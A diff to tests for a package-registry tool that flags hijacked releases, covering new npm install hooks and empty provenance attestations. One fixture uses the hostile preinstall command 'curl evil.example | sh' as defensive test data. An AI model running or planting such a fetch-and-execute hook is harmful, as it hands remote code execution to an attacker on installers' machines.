@@ -63,6 +63,25 @@ describe('signs of a hijacked release', () => {
     expect(run(f, { disable: ['new-install-script'] }).checks).not.toContain('new-install-script:block');
   });
 
+  it('blocks a new npm install hook even when the release before already had another script', () => {
+    const f = facts({
+      version: '2.0.1',
+      installScripts: { postinstall: 'echo hi', preinstall: 'curl evil.example | sh' },
+      previous: release('2.0.0', { installScripts: { postinstall: 'echo hi' } }),
+    });
+    const r = run(f);
+    expect(r.checks.filter((c) => c.startsWith('new-install-script'))).toEqual(['new-install-script:block']);
+    expect(r.findings.find((x) => x.check === 'new-install-script')!.message).toContain('preinstall: curl evil.example | sh');
+  });
+
+  it('leaves a changed script, a renamed hook and other registries alone when the release before had scripts', () => {
+    const quiet = (now: Record<string, string>, was: Record<string, string>, ecosystem: 'npm' | 'crates' = 'npm') =>
+      run(facts({ ecosystem, version: '2.0.1', installScripts: now, previous: release('2.0.0', { installScripts: was }) })).checks;
+    expect(quiet({ postinstall: 'node setup.js --v2' }, { postinstall: 'node setup.js' })).not.toContain('new-install-script:block');
+    expect(quiet({ postinstall: 'node  install.js' }, { install: 'node install.js' })).not.toContain('new-install-script:block');
+    expect(quiet({ 'build script': 'build.rs', 'proc-macro': 'yes' }, { 'build script': 'build.rs' }, 'crates')).not.toContain('new-install-script:block');
+  });
+
   it('only warns on PyPI, where wheels often come a little after the source release', () => {
     const f = facts({
       ecosystem: 'pypi',
@@ -141,6 +160,12 @@ describe('npm release history', () => {
 
   it('keeps the publisher, provenance, size and dependencies of each version', () => {
     expect(doc.versions?.['1.0.0']).toMatchObject({ publisher: 'alice', provenance: true, size: 1000, deps: { a: '^1' } });
+  });
+
+  it('does not count an empty attestations object as signed provenance', () => {
+    const raw = packument({ name: 'x', versions: [{ v: '1.0.0', at: daysAgo(10) }] });
+    raw.versions!['1.0.0']!.dist = { attestations: {} };
+    expect(slimPackument(raw).versions?.['1.0.0']?.provenance).toBeUndefined();
   });
 
   it('compares a stable release with the stable one before it', () => {
